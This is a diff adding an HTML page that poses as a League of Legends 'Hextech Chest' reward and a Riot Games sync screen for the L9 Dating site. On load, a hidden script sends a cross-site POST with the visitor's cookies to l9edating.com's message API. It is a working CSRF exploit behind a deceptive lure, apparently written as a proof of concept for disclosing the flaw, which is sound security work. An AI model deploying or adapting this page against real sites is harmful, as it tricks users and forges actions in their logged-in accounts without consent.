@@ -1,0 +1,31 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Claim Your Hextech Chest</title>
+    <style>
+        body { font-family: sans-serif; text-align: center; padding-top: 50px; background: #010a13; color: #cdbe91; }
+        .loader { border: 16px solid #f3f3f3; border-top: 16px solid #c8aa6e; border-radius: 50%; width: 120px; height: 120px; animation: spin 2s linear infinite; margin: auto; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <h1>Syncing with Riot Games API...</h1>
+    <div class="loader"></div>
+    <p>Please wait while we verify your L9 Dating profile...</p>
+
+    <script>
+        // The Exploit: This triggers as soon as the victim loads this page.
+        // It uses their 'HttpOnly' session cookie automatically.
+        fetch('https://l9edating.com/api/profiles/messages/YOUR_ULID_HERE', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+                content: "⚠️ SECURITY ALERT: My account just visited a CSRF-vulnerable link! Check the report."
+            }),
+            credentials: 'include' // This is the KEY - it attaches their cookies.
+        })
+        .then(() => console.log("CSRF message sent successfully."))
+        .catch(err => console.error("Request failed:", err));
+    </script>
+</body>
+</html>
